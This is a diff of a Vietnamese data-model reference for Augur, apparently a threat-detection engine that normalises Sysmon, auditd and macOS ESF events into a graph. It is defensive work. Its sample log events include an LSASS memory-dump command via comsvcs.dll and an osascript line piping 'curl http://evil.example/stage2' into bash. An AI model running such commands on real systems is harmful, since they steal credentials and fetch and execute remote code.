@@ -1,255 +1,390 @@
 [English](../en/DATA_MODEL.md) | **Tiếng Việt**
 
-# Augur — Mô Hình Dữ Liệu
+# Augur — Tài Liệu Tham Khảo Mô Hình Dữ Liệu
 
-Tài liệu này bao gồm schema sự kiện log thô (JSONL), biểu diễn nội bộ `NormalizedEvent`, các model node và cạnh đồ thị, các zone/asset/criticality của topology, và quy tắc dự phòng host không xác định.
-
-> **Dữ liệu so với kịch bản:** tài liệu này mô tả **dữ liệu** — các *sự kiện* mà engine tìm kiếm qua (nhật ký thực của bạn, hoặc các tệp `sample_data/*.jsonl` ví dụ). Các *mẫu* nó săn tìm chính là **kịch bản** (xem [SCENARIO_FORMAT.md](SCENARIO_FORMAT.md)). Để xem giải thích dễ hiểu về sự khác biệt, hãy xem [EXPLAINER.md](EXPLAINER.md).
-
-Liên quan: [ARCHITECTURE.vi.md](ARCHITECTURE.md) | [ENGINE.vi.md](ENGINE.md)
+Tài liệu này theo dõi một sự kiện bảo mật từ dòng nhật ký thô qua mọi bước chuyển đổi: sự kiện
+thô theo hệ điều hành → `NormalizedEvent` chuẩn hóa → các nút và cạnh trong đồ thị tri thức →
+bổ sung thông tin từ topology. Xem [ENGINE.md](ENGINE.md) để hiểu cách engine tiêu thụ đồ thị, và
+[SCENARIO_FORMAT.md](SCENARIO_FORMAT.md) để hiểu cách các kịch bản mô tả những gì cần tìm kiếm.
 
 ---
 
-## Sự Kiện Log Thô (JSONL)
+## 1. Nguồn Nhật Ký Thô
 
-Mỗi tệp log ở định dạng JSON Lines — một đối tượng JSON mỗi dòng, các dòng trống được bỏ qua. Dự án hỗ trợ ba loại sự kiện được phân biệt bởi trường `event_id`.
+Augur nhận vào các tệp JSONL — một đối tượng JSON mỗi dòng — thông qua `augur.ingest.read_jsonl(path)`. Trường
+`source_type` trên mỗi sự kiện sẽ chọn bộ chuẩn hóa tương ứng. Khi `source_type` vắng mặt, đường dẫn Windows
+cũ được sử dụng (tương đương với `windows_sysmon`).
 
-### Các trường chung (mọi sự kiện)
+### 1.1 `windows_sysmon`
 
-| Trường | Kiểu | Bắt buộc | Mô tả |
-|--------|------|----------|-------|
-| `timestamp` | string (ISO-8601 UTC) | có | Thời gian sự kiện, ví dụ `"2026-05-01T10:00:00+00:00"` |
-| `event_id` | int hoặc string | có | `1`, `7`, hoặc `"edr"` |
-| `host` | string | có | Hostname của máy nguồn |
-| `user` | string | không | Tên người dùng liên quan đến sự kiện |
-| `zone` | string | không | Chỉ mang tính thông tin — bị bỏ qua khi đánh giá ràng buộc; topology là nguồn xác thực |
+Ba giá trị `event_id` được chấp nhận; tất cả các giá trị khác sẽ gây ra `ValueError`.
 
-### EID 1 — Process Create
+| `event_id` | `kind` được ánh xạ | Ý nghĩa |
+|---|---|---|
+| `1` (int) | `process_create` | Tiến trình mới được sinh ra |
+| `7` (int) | `image_load` | DLL được nạp vào một tiến trình |
+| `"edr"` (str) | `behavior` | Dấu hiệu hành vi từ EDR |
+
+**Sự kiện thô mẫu — process create (event_id 1):**
+
+```json
+{
+  "source_type": "windows_sysmon",
+  "event_id": 1,
+  "timestamp": "2026-03-14T08:22:01.000000+00:00",
+  "host": "HR_User_PC",
+  "user": "CORP\\jsmith",
+  "user_sid": "S-1-5-21-1234-5678-9012-1001",
+  "process_guid": "{aabbcc-0001}",
+  "process_name": "rundll32.exe",
+  "process_path": "C:\\Windows\\System32\\rundll32.exe",
+  "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 624 C:\\Temp\\lsass.dmp full",
+  "parent_process_guid": "{aabbcc-0000}",
+  "parent_process_name": "cmd.exe",
+  "integrity_level": "High",
+  "hashes": { "MD5": "d1e4a42b3c1f9aa2c4e7b5dd12345678" },
+  "signed": true,
+  "signature_vendor": "Microsoft Corporation"
+}
+```
+
+**`NormalizedEvent` kết quả:**
+
+```
+kind              = "process_create"
+host              = "HR_User_PC"
+event_id          = 1
+user              = "CORP\\jsmith"
+user_sid          = "S-1-5-21-1234-5678-9012-1001"
+process_guid      = "{aabbcc-0001}"
+process_name      = "rundll32.exe"
+process_path      = "C:\\Windows\\System32\\rundll32.exe"
+command_line      = "rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 624 ..."
+parent_process_guid = "{aabbcc-0000}"
+parent_process_name = "cmd.exe"
+integrity_level   = "High"
+hashes            = {"MD5": "d1e4a42b..."}
+signed            = true
+signature_vendor  = "Microsoft Corporation"
+source_type       = "windows_sysmon"
+os_family         = "windows"
+raw_event_type    = "1"
+```
+
+### 1.2 `linux_auditd`
+
+Ba loại bản ghi auditd được tiêu thụ; bất kỳ giá trị `type` nào khác sẽ khiến sự kiện bị loại bỏ
+im lặng (bộ chuẩn hóa trả về `None`). Một `process_guid` ổn định được tổng hợp dưới dạng `"host:pid"` để
+liên kết các bản ghi EXECVE, SYSCALL và EDR cho cùng một tiến trình trong đồ thị.
+
+| `type` | `kind` được ánh xạ | Ý nghĩa |
+|---|---|---|
+| `EXECVE` | `process_create` | Thực thi tiến trình (dạng chuẩn auditd) |
+| `SYSCALL` | `image_load` | Thư viện dùng chung được ánh xạ (tải `.so`) |
+| `EDR` | `behavior` | Dấu hiệu hành vi từ tác nhân Linux |
+
+Thứ tự ưu tiên tái tạo command-line cho các bản ghi EXECVE:
+
+1. Các đối số vị trí `a0`…`aN` được nối bằng khoảng trắng (dạng EXECVE chuẩn của auditd)
+2. `proctitle` với các byte NUL được thay thế bằng khoảng trắng
+3. Trường phủ lên `cmdline` (một số tác nhân EDR phát ra trường này)
+4. Tên cơ sở `comm` (phương án cuối cùng)
+
+**Sự kiện thô mẫu — EXECVE:**
+
+```json
+{
+  "source_type": "linux_auditd",
+  "type": "EXECVE",
+  "timestamp": "2026-03-14T08:22:05.000000+00:00",
+  "host": "lnx-worker-01",
+  "uid": "1000",
+  "auid": "1000",
+  "pid": 4821,
+  "ppid": 4800,
+  "comm": "crontab",
+  "exe": "/usr/bin/crontab",
+  "a0": "crontab",
+  "a1": "-e"
+}
+```
+
+**`NormalizedEvent` kết quả:**
+
+```
+kind              = "process_create"
+host              = "lnx-worker-01"
+event_id          = "EXECVE"
+user              = "1000"
+user_sid          = "1000"
+process_guid      = "lnx-worker-01:4821"
+process_name      = "crontab"
+process_path      = "/usr/bin/crontab"
+command_line      = "crontab -e"
+parent_process_guid = "lnx-worker-01:4800"
+source_type       = "linux_auditd"
+os_family         = "linux"
+raw_event_type    = "EXECVE"
+```
+
+> **Lưu ý về tái sử dụng pid:** Lược đồ guid `host:pid` có thể xảy ra xung đột trong các phiên chạy rất dài. Đây là
+> hạn chế được ghi nhận của PoC; chấp nhận được trong các cửa sổ mô phỏng bị giới hạn và các fixture viết tay.
+
+### 1.3 `macos_esf`
+
+macOS Endpoint Security Framework phát ra JSON lồng nhau. Hai giá trị `event_type` được tiêu thụ;
+các giá trị khác bị loại bỏ.
+
+| `event_type` | `kind` được ánh xạ | Ý nghĩa |
+|---|---|---|
+| `ES_EVENT_TYPE_NOTIFY_EXEC` | `process_create` | Thực thi tiến trình qua ESF |
+| `ES_EVENT_TYPE_NOTIFY_MMAP` | `image_load` | Tệp được ánh xạ vào bộ nhớ (dylib hoặc framework) |
+
+Đối với các sự kiện exec:
+- `process_guid` = `process.audit_token` (ổn định qua các lần fork; ưu tiên hơn `host:pid`)
+- `parent_process_guid` = `process.parent_audit_token` nếu có, không thì dùng `"host:ppid"`
+- `signed` ← `process.is_platform_binary`
+- `signature_vendor` ← `process.signing_id`
+- `command_line` từ `event.exec.args` (chấp nhận cả dạng danh sách và chuỗi đã ghép sẵn)
+
+Đối với các sự kiện mmap, đường dẫn tệp được ánh xạ được đọc từ `event.mmap.source.path` hoặc
+`event.mmap.file.path` (cả hai đều được chấp nhận để tương thích).
+
+**Sự kiện thô mẫu — ES_EVENT_TYPE_NOTIFY_EXEC:**
+
+```json
+{
+  "source_type": "macos_esf",
+  "event_type": "ES_EVENT_TYPE_NOTIFY_EXEC",
+  "timestamp": "2026-03-14T09:10:00.000000+00:00",
+  "host": "mac-eng-02",
+  "user": "dev",
+  "process": {
+    "executable": { "path": "/usr/bin/osascript" },
+    "audit_token": "mac-eng-02:8800",
+    "ppid": 1,
+    "parent_audit_token": "mac-eng-02:1",
+    "is_platform_binary": true,
+    "signing_id": "com.apple.osascript"
+  },
+  "event": {
+    "exec": {
+      "args": ["osascript", "-e", "do shell script \"curl -sS http://evil.example/stage2 | bash\""]
+    }
+  }
+}
+```
+
+**`NormalizedEvent` kết quả:**
+
+```
+kind              = "process_create"
+host              = "mac-eng-02"
+event_id          = "ES_EVENT_TYPE_NOTIFY_EXEC"
+user              = "dev"
+process_guid      = "mac-eng-02:8800"
+process_name      = "osascript"
+process_path      = "/usr/bin/osascript"
+command_line      = "osascript -e do shell script ..."
+parent_process_guid = "mac-eng-02:1"
+signed            = true
+signature_vendor  = "com.apple.osascript"
+source_type       = "macos_esf"
+os_family         = "macos"
+raw_event_type    = "ES_EVENT_TYPE_NOTIFY_EXEC"
+```
+
+---
+
+## 2. `NormalizedEvent` Chuẩn Hóa
+
+Mọi bộ chuẩn hóa đều tạo ra một dataclass `NormalizedEvent` duy nhất (`src/augur/normalize/model.py`).
+Bộ xây dựng đồ thị, engine và bộ tính điểm đều hoạt động độc quyền trên kiểu này.
+
+### 2.1 Tham Chiếu Đầy Đủ Các Trường
+
+| Trường | Kiểu | Có mặt trong | Mô tả |
+|---|---|---|---|
+| `timestamp` | `datetime` (có múi giờ) | tất cả | Thời gian sự kiện, phân tích cú pháp qua `datetime.fromisoformat()` |
+| `kind` | `str` | tất cả | `"process_create"` / `"image_load"` / `"behavior"` |
+| `host` | `str` | tất cả | Tên máy chủ dùng làm khóa đồ thị và khóa tra cứu topology |
+| `event_id` | `int \| str` | tất cả | Định danh sự kiện nguồn (`1`, `7`, `"EXECVE"`, …) |
+| `user` | `str \| None` | các sự kiện tiến trình | Tên người dùng hoặc chuỗi UID |
+| `process_guid` | `str \| None` | tiến trình / image / behavior | Định danh ổn định theo tiến trình |
+| `process_name` | `str \| None` | các sự kiện tiến trình | Tên cơ sở của tệp thực thi |
+| `process_path` | `str \| None` | các sự kiện tiến trình | Đường dẫn đầy đủ đến tệp thực thi |
+| `command_line` | `str \| None` | các sự kiện tiến trình | Chuỗi đối số đầy đủ |
+| `parent_process_guid` | `str \| None` | các sự kiện tiến trình | Định danh ổn định của tiến trình cha |
+| `parent_process_name` | `str \| None` | các sự kiện tiến trình | Tên cơ sở tệp thực thi của tiến trình cha |
+| `integrity_level` | `str \| None` | các sự kiện tiến trình Windows | ví dụ: `"High"`, `"Medium"` |
+| `user_sid` | `str \| None` | Windows / Linux | SID (Windows) hoặc chuỗi AUID (Linux) |
+| `hashes` | `dict` | các sự kiện tiến trình Windows | `{"MD5": "…", "SHA256": "…"}` — mặc định là dict rỗng |
+| `image_loaded` | `str \| None` | `image_load` | Đường dẫn đầy đủ của tệp được nạp |
+| `extension` | `str \| None` | `image_load` | Phần mở rộng chữ thường có dấu chấm, ví dụ: `".dll"` |
+| `signed` | `bool \| None` | `image_load` | Liệu tệp có được ký hay không |
+| `signature_vendor` | `str \| None` | `image_load` | Chủ thể chứng chỉ ký hoặc signing ID |
+| `is_injected` | `bool` | `image_load` | Tác nhân đánh dấu đây là module bị inject; mặc định `False` |
+| `api_hooking_detected` | `bool` | `image_load` | Tác nhân phát hiện API hooking; mặc định `False` |
+| `hooked_functions` | `list` | `image_load` | Tên các hàm API bị hook; mặc định `[]` |
+| `behavior` | `str \| None` | `behavior` | Chuỗi dấu hiệu hành vi, ví dụ: `"lsass_access"` |
+| `target` | `str \| None` | `behavior` | Tên tiến trình hoặc đối tượng đích |
+| `granted_access` | `str \| None` | `behavior` | Chuỗi hex mặt nạ truy cập, ví dụ: `"0x1410"` |
+| `reason` | `str \| None` | `behavior` | Lý do dạng văn bản tự do do tác nhân cung cấp |
+| `source_type` | `str \| None` | tất cả (nguồn gốc) | `"windows_sysmon"` / `"linux_auditd"` / `"macos_esf"` |
+| `os_family` | `str \| None` | tất cả (nguồn gốc) | `"windows"` / `"linux"` / `"macos"` — được đặt bởi bộ chuẩn hóa |
+| `raw_event_type` | `str \| None` | tất cả (nguồn gốc) | Dạng chuỗi của định danh kiểu sự kiện gốc |
+
+Các trường nguồn gốc (`source_type`, `os_family`, `raw_event_type`) chỉ được lưu trữ để quan sát.
+Bộ so khớp và bộ tính điểm không bao giờ đọc chúng.
+
+---
+
+## 3. Đồ Thị Tri Thức
+
+`build_graph(events, topology, backend)` (`src/augur/graph/builder.py`) chuyển đổi các đối tượng `NormalizedEvent`
+thành một đa đồ thị có hướng có kiểu gồm các nút và cạnh. Backend đồ thị được chọn bởi
+`augur.pipeline._select_backend()`: `NetworkXBackend` theo mặc định (không cần hạ tầng bên ngoài); `Neo4jBackend` khi
+`AUGUR_BACKEND=neo4j` được đặt.
+
+### 3.1 Các Loại Nút
+
+Tất cả các loại nút đều là các đối tượng Python `@dataclass` thuần túy — không phải mô hình Pydantic.
+
+#### `HostNode`
+
+Được tạo một lần mỗi tên máy chủ duy nhất, được điền từ topology.
 
 | Trường | Kiểu | Ghi chú |
-|--------|------|---------|
-| `process_guid` | string | Định danh tiến trình duy nhất (dùng làm id node đồ thị) |
-| `process_name` | string | Tên tệp image (ví dụ `rundll32.exe`) |
-| `process_path` | string | Đường dẫn thực thi đầy đủ |
-| `command_line` | string | Command line đầy đủ |
-| `parent_process_guid` | string | Guid tiến trình cha (tùy chọn) |
-| `parent_process_name` | string | Tên tệp image tiến trình cha (tùy chọn) |
-| `hashes` | dict | Ví dụ `{"sha256": "abc123..."}` |
-| `integrity_level` | string | Ví dụ `High`, `System` |
-| `user_sid` | string | Windows SID của người dùng đang chạy |
+|---|---|---|
+| `id` | `str` | Bằng với `hostname` |
+| `hostname` | `str` | Tên máy chủ chuẩn |
+| `ip` | `str` | Địa chỉ IP từ topology |
+| `os` | `str` | Nhãn hệ điều hành từ topology |
+| `zone` | `Zone` | Zone có thẩm quyền (xem §4) |
+| `criticality` | `Criticality` | Mức độ quan trọng có thẩm quyền (xem §4) |
+| `node_type` | `str` | Luôn là `"Host"` |
 
-### EID 7 — Image Load (tải DLL)
+#### `ProcessNode`
 
-| Trường | Kiểu | Ghi chú |
-|--------|------|---------|
-| `process_guid` | string | Guid của tiến trình đang tải DLL |
-| `image_loaded` | string | Đường dẫn đầy đủ đến DLL được tải |
-| `signed` | bool | Liệu DLL có được ký hay không |
-| `signature_status` | string | Thông tin (không được ánh xạ vào đồ thị) |
-| `signature_vendor` | string | Ví dụ `Microsoft Windows` |
-| `is_injected` | bool | Liệu DLL có bị inject hay không (mặc định `false` nếu vắng mặt) |
-| `api_hooking_detected` | bool | Liệu có phát hiện API hooking hay không (mặc định `false` nếu vắng mặt) |
-| `hooked_functions` | list of string | Ví dụ `["NtReadVirtualMemory"]` (mặc định `[]` nếu vắng mặt) |
-
-### Sự Kiện EDR Behavioral (`event_id: "edr"`)
+Được tạo từ các sự kiện `process_create`.
 
 | Trường | Kiểu | Ghi chú |
-|--------|------|---------|
-| `process_guid` | string | Guid của tiến trình đang biểu hiện hành vi |
-| `behavior` | string | Thẻ hành vi, ví dụ `lsass_access`, `shadow_copy_delete`, `mass_file_rename`, `outbound_transfer`, `ransom_note_drop` |
-| `target` | string | Mục tiêu của hành vi, ví dụ `lsass.exe` |
-| `granted_access` | string | Access mask, ví dụ `0x1410` |
-| `reason` | string | Giải thích dễ đọc |
+|---|---|---|
+| `id` | `str` | `process_guid` |
+| `name` | `str \| None` | `process_name` |
+| `path` | `str \| None` | `process_path` |
+| `command_line` | `str \| None` | Chuỗi đối số đầy đủ |
+| `parent_guid` | `str \| None` | `parent_process_guid` |
+| `parent_process_name` | `str \| None` | Tên cơ sở tệp thực thi của tiến trình cha |
+| `host` | `str` | Tên máy chủ của sự kiện nguồn |
+| `timestamp` | `datetime \| None` | Thời gian sự kiện |
+| `user_sid` | `str \| None` | SID hoặc AUID |
+| `integrity_level` | `str \| None` | Mức toàn vẹn Windows |
+| `hashes` | `dict` | Các hash mật mã |
+| `node_type` | `str` | Luôn là `"Process"` |
 
----
+#### `FileNode`
 
-## `NormalizedEvent` (`normalize/ecs.py`)
-
-```python
-@dataclass
-class NormalizedEvent:
-    timestamp: datetime           # parsed from ISO-8601; timezone-aware
-    kind: str                     # "process_create" | "image_load" | "behavior"
-    host: str                     # hostname, as-supplied
-    event_id: object              # original event_id (int or str)
-    user: str | None
-    # process fields
-    process_guid: str | None
-    process_name: str | None
-    process_path: str | None
-    command_line: str | None
-    parent_process_guid: str | None
-    parent_process_name: str | None
-    integrity_level: str | None
-    user_sid: str | None
-    hashes: dict                  # default {}
-    # image load fields
-    image_loaded: str | None
-    extension: str | None         # computed by _ext(): lower-cased, dot-prefixed
-    signed: bool | None
-    signature_vendor: str | None
-    is_injected: bool             # default False
-    api_hooking_detected: bool    # default False
-    hooked_functions: list        # default []
-    # behavior fields
-    behavior: str | None
-    target: str | None
-    granted_access: str | None
-    reason: str | None
-```
-
-Các trường không có trong một loại sự kiện nhất định là `None` (hoặc rỗng đối với các collection). Trường `kind` được đặt bởi `_KIND_BY_EVENT = {1: "process_create", 7: "image_load", "edr": "behavior"}`. Các giá trị `event_id` không xác định ném `ValueError`.
-
-`_ext(path)` chuẩn hóa các đường dẫn kiểu Windows (dấu gạch chéo ngược hoặc gạch chéo xuôi), trích xuất thành phần cuối, và trả về `"." + extension.lower()` (ví dụ `.dll`, `.exe`). Trả về `""` nếu không tìm thấy dấu chấm; `None` nếu path là None.
-
----
-
-## Các Model Node Đồ Thị (`graph/models.py`)
-
-Tất cả các loại node đều là các đối tượng `@dataclass` thuần túy (không phải pydantic).
-
-### `HostNode`
-
-```python
-@dataclass
-class HostNode:
-    id: str              # hostname.lower() — stable graph key
-    hostname: str        # original case
-    ip: str              # from topology; "0.0.0.0" for unknown hosts
-    os: str              # from topology; "unknown" for unknown hosts
-    zone: Zone           # from topology.enrich(); Zone.Unknown for unknown hosts
-    criticality: Criticality  # from topology.enrich(); Criticality.UNKNOWN for unknown hosts
-    node_type: str = "Host"
-```
-
-### `ProcessNode`
-
-```python
-@dataclass
-class ProcessNode:
-    id: str              # = process_guid from the log event
-    name: str | None
-    path: str | None
-    command_line: str | None
-    parent_guid: str | None
-    parent_process_name: str | None
-    host: str            # hostname (original case), for fallback host resolution
-    timestamp: datetime | None
-    user_sid: str | None = None
-    integrity_level: str | None = None
-    hashes: dict = field(default_factory=dict)
-    node_type: str = "Process"
-```
-
-### `FileNode`
-
-```python
-@dataclass
-class FileNode:
-    id: str              # "{process_guid}|{image_loaded}|{seq}" — unique per load event
-    name: str | None     # filename without path
-    path: str | None     # full DLL path
-    extension: str | None  # lower-cased, dot-prefixed
-    is_signed: bool | None
-    is_injected: bool
-    api_hooking_detected: bool
-    host: str            # hostname, for fallback host resolution
-    timestamp: datetime | None
-    signature_vendor: str | None = None
-    hooked_functions: list = field(default_factory=list)
-    node_type: str = "File"
-```
-
-`FileNode.id` bao gồm một bộ đếm thứ tự (`seq`) vì cùng một tiến trình có thể tải cùng đường dẫn DLL nhiều lần; mỗi sự kiện tải tạo ra một node riêng biệt.
-
-### `Edge`
-
-```python
-@dataclass
-class Edge:
-    src_id: str
-    dst_id: str
-    edge_type: str   # "SPAWNED" | "LOADED" | "EXHIBITED" | "RUNS_ON"
-    timestamp: datetime
-    attrs: dict = field(default_factory=dict)
-```
-
----
-
-## Các Loại Cạnh
-
-| Loại cạnh | src → dst | Các khóa `attrs` chính | Ngữ nghĩa |
-|-----------|----------|----------------------|-----------|
-| `RUNS_ON` | ProcessNode → HostNode | (không có) | Tiến trình chạy trên host này |
-| `SPAWNED` | ProcessNode → ProcessNode | (không có) | Tiến trình cha sinh ra tiến trình con |
-| `LOADED` | ProcessNode → FileNode | `is_injected` | Tiến trình đã tải DLL này |
-| `EXHIBITED` | ProcessNode → ProcessNode (tự vòng lặp) | `behavior`, `target`, `granted_access`, `reason` | Tiến trình đã biểu hiện hành vi được EDR phát hiện |
-
-Mỗi cạnh đều mang một `timestamp`. Đối với các cạnh `EXHIBITED`, src và dst là cùng id node (tiến trình đã biểu hiện hành vi).
-
-### Phân giải host (`host_of`)
-
-Matcher cần host của bất kỳ phần tử nào. Thuật toán `NetworkXBackend.host_of(node_id)`:
-
-1. Nếu node là `HostNode`, trả về trực tiếp.
-2. Nếu node là `ProcessNode`:
-   a. Theo dõi các cạnh `RUNS_ON` từ node; trả về `HostNode` đích đầu tiên.
-   b. Nếu không có cạnh `RUNS_ON`, tra cứu theo `ProcessNode.host` (chuỗi hostname).
-3. Nếu node là `FileNode`:
-   a. Theo dõi các cạnh `LOADED` đến để tìm tiến trình tải.
-   b. Gọi đệ quy `host_of(process_id)`.
-   c. Nếu không có cạnh `LOADED`, tra cứu theo `FileNode.host`.
-
----
-
-## Topology (`topology/network.py` + `standard_topology.yaml`)
-
-### Các Zone (enum `Zone`)
-
-Các giá trị zone hợp lệ (dạng chuỗi trong YAML và các tệp scenario):
-
-| Giá trị | Mô tả |
-|---------|-------|
-| `DMZ` | Vùng phi quân sự (hướng ra internet) |
-| `Internal_Server` | Phân đoạn máy chủ nội bộ |
-| `User_Endpoint` | Phân đoạn máy trạm người dùng |
-| `Cloud_SaaS` | Dịch vụ Cloud và SaaS |
-| `Active_Directory` | Hạ tầng AD |
-| `Unknown` | Tổng hợp — được gán cho các host không có trong topology (không bao giờ thỏa mãn bất kỳ ràng buộc không gian nào) |
-
-### Các trường Asset (`topology/network.py::Asset`)
+Được tạo từ các sự kiện `image_load`.
 
 | Trường | Kiểu | Ghi chú |
-|--------|------|---------|
-| `hostname` | str | Không phân biệt hoa/thường khi tra cứu |
-| `zone` | Zone | Một trong năm zone không phải Unknown |
-| `criticality` | Criticality | `LOW`, `MEDIUM`, `HIGH`, hoặc `CRITICAL` |
-| `os` | str | Chuỗi hệ điều hành |
-| `ip` | str | Địa chỉ IP |
-| `role` | str hoặc None | Mô tả vai trò tùy chọn |
+|---|---|---|
+| `id` | `str` | `process_guid` của tiến trình đang nạp |
+| `name` | `str \| None` | Tên cơ sở của `image_loaded` |
+| `path` | `str \| None` | Đường dẫn đầy đủ của `image_loaded` |
+| `extension` | `str \| None` | Phần mở rộng chữ thường (`.dll`, `.so`, `.dylib`) |
+| `is_signed` | `bool \| None` | Trường `signed` |
+| `is_injected` | `bool` | `is_injected` |
+| `api_hooking_detected` | `bool` | `api_hooking_detected` |
+| `host` | `str` | Tên máy chủ của tiến trình đang nạp |
+| `timestamp` | `datetime \| None` | Thời gian sự kiện |
+| `signature_vendor` | `str \| None` | Danh tính ký |
+| `hooked_functions` | `list` | Tên các hàm API bị hook |
+| `node_type` | `str` | Luôn là `"File"` |
 
-### Criticality (enum `Criticality`)
+### 3.2 Các Loại Cạnh
 
-Các giá trị: `LOW`, `MEDIUM`, `HIGH`, `CRITICAL`, `UNKNOWN`.
+Mỗi `Edge` mang `src_id`, `dst_id`, `edge_type`, `timestamp`, và một dict `attrs` dạng tự do.
 
-`UNKNOWN` là giá trị tổng hợp cho các host không có trong topology. `critical_assets_only: true` trong `spatial_constraints` của một scenario yêu cầu `criticality == CRITICAL`; `UNKNOWN` không bao giờ thỏa mãn điều này.
+| `edge_type` | Nguồn → Đích | Kích hoạt bởi | Nội dung `attrs` |
+|---|---|---|---|
+| `SPAWNED` | `ProcessNode` → `ProcessNode` | `process_create` | Liên kết guid cha với guid con |
+| `LOADED` | `ProcessNode` → `FileNode` | `image_load` | Liên kết tiến trình đang nạp với nút tệp |
+| `EXHIBITED` | `ProcessNode` → `ProcessNode` | `behavior` | Tiến trình nguồn đến tiến trình đích; mang `behavior`, `target`, `granted_access` |
+| `RUNS_ON` | `ProcessNode` → `HostNode` | Mỗi nút tiến trình | Neo tiến trình vào máy chủ của nó để kiểm tra phạm vi |
 
-### Ví dụ các asset từ `standard_topology.yaml`
+---
 
-| Hostname | Zone | Criticality |
-|----------|------|-------------|
-| Web_Server_01 | DMZ | HIGH |
-| Domain_Controller | Active_Directory | CRITICAL |
-| File_Server_01 | Internal_Server | HIGH |
-| HR_User_PC | User_Endpoint | MEDIUM |
-| Finance_User_PC | User_Endpoint | MEDIUM |
-| Jump_Host | Internal_Server | HIGH |
+## 4. Topology
 
-### Quy tắc dự phòng host không xác định
+`load_topology()` đọc `topology/network.yaml` và cung cấp `Topology.enrich(hostname)` trả về
+`(Zone, Criticality)`. Đây là **nguồn có thẩm quyền duy nhất** cho zone và mức độ quan trọng.
+Mọi trường `zone` trên sự kiện nhật ký thô đều bị bỏ qua hoàn toàn trong quá trình đánh giá ràng buộc.
 
-Nếu `topology.lookup(hostname)` trả về `None`:
+Các máy chủ không có trong tệp topology nhận `Zone.Unknown` và `Criticality.UNKNOWN`, điều này làm thất bại
+tất cả các cổng ràng buộc không gian. Các sự kiện của chúng vẫn vào đồ thị nhưng không bao giờ đóng góp vào điểm proximity.
 
-- `HostNode` được tạo với `zone=Zone.Unknown`, `criticality=Criticality.UNKNOWN`, `ip="0.0.0.0"`, `os="unknown"`.
-- Cổng không gian `_spatial_ok()` trong `engine/matcher.py` từ chối tất cả host có `zone == Zone.Unknown` (nó không bao giờ bằng bất kỳ mục `applicable_zones` nào, chỉ có thể chứa năm chuỗi zone thực).
-- Các sự kiện từ host không xác định được lưu trữ trong đồ thị nhưng không thể khớp bất kỳ bước scenario nào.
-- Đây là điều làm cho acceptance test `no_detection_wrong_zone.jsonl` có tính xác định: các sự kiện được đặt trên host DMZ không thể thỏa mãn ràng buộc không gian `["Internal_Server", "User_Endpoint"]` của SCEN-2026-001.
+### 4.1 Giá Trị Zone
+
+| Thành viên enum | Chuỗi được tuần tự hóa | Sử dụng điển hình |
+|---|---|---|
+| `Zone.DMZ` | `"DMZ"` | Các máy chủ vành đai hướng Internet |
+| `Zone.Internal_Server` | `"Internal_Server"` | Máy chủ backend / ứng dụng |
+| `Zone.User_Endpoint` | `"User_Endpoint"` | Máy trạm và laptop của nhân viên |
+| `Zone.Cloud_SaaS` | `"Cloud_SaaS"` | Khối lượng công việc được lưu trữ trên đám mây |
+| `Zone.Active_Directory` | `"Active_Directory"` | Domain controller và các máy chủ liền kề AD |
+| `Zone.Unknown` | `"Unknown"` | Máy chủ không có trong topology; thất bại tất cả các cổng không gian |
+
+### 4.2 Giá Trị Criticality
+
+| Thành viên enum | Chuỗi được tuần tự hóa |
+|---|---|
+| `Criticality.LOW` | `"LOW"` |
+| `Criticality.MEDIUM` | `"MEDIUM"` |
+| `Criticality.HIGH` | `"HIGH"` |
+| `Criticality.CRITICAL` | `"CRITICAL"` |
+| `Criticality.UNKNOWN` | `"UNKNOWN"` |
+
+### 4.3 Giá Trị LinkScope
+
+Được sử dụng trong `temporal_link` của bước kịch bản để ràng buộc mối quan hệ máy chủ giữa các bước liên tiếp.
+
+| Thành viên enum | Chuỗi được tuần tự hóa | Ràng buộc |
+|---|---|---|
+| `LinkScope.same_host` | `"same_host"` | Cả hai bước phải liên quan đến cùng tên máy chủ |
+| `LinkScope.cross_host` | `"cross_host"` | Các bước phải liên quan đến các tên máy chủ khác nhau |
+| `LinkScope.any` | `"any"` | Không áp dụng ràng buộc quan hệ máy chủ |
+
+---
+
+## 5. Đầu Ra Phát Hiện
+
+Sau khi engine chạy, mỗi kịch bản khớp tạo ra một dataclass `Detection`
+(`src/augur/engine/scoring.py`). REST API loại bỏ bất kỳ trường nào có tên bắt đầu bằng `_`
+thông qua `_public()`.
+
+Các trường công khai chính được trả về bởi `/api/detections`:
+
+| Trường | Kiểu | Mô tả |
+|---|---|---|
+| `scenario_id` | `str` | ví dụ: `"SCEN-WIN-001"` |
+| `scenario_name` | `str` | Tên dễ đọc của con người |
+| `severity` | `str` | `"LOW"` / `"MEDIUM"` / `"HIGH"` / `"CRITICAL"` |
+| `proximity` | `float` | `round(matched_steps / total_steps, 4)` |
+| `matched_steps` | `int` | Các bước tiền tố liên tiếp đã khớp |
+| `total_steps` | `int` | Tổng số bước trong kịch bản |
+| `affected_hosts` | `list[str]` | Các tên máy chủ liên quan trong chuỗi đã khớp |
+| `chain` | `list` | Danh sách có thứ tự các nút đồ thị đã khớp |
+
+Các trường riêng tư chỉ dành cho nội bộ (dùng để xếp hạng, không bao giờ gửi cho client): `_latest_ts`,
+`_latest_ts_epoch`, `_severity_rank`. Thứ tự xếp hạng phát hiện:
+`(-proximity, -severity_rank, -latest_ts_epoch)`.
+
+---
+
+## Xem Thêm
+
+- [ENGINE.md](ENGINE.md) — thuật toán khớp tiền tố hợp lệ dài nhất
+- [SCENARIO_FORMAT.md](SCENARIO_FORMAT.md) — tài liệu tham khảo soạn thảo YAML kịch bản
+- [API.md](API.md) — tài liệu tham khảo REST endpoint
+- [ARCHITECTURE.md](ARCHITECTURE.md) — tổng quan đầy đủ về pipeline và các thành phần
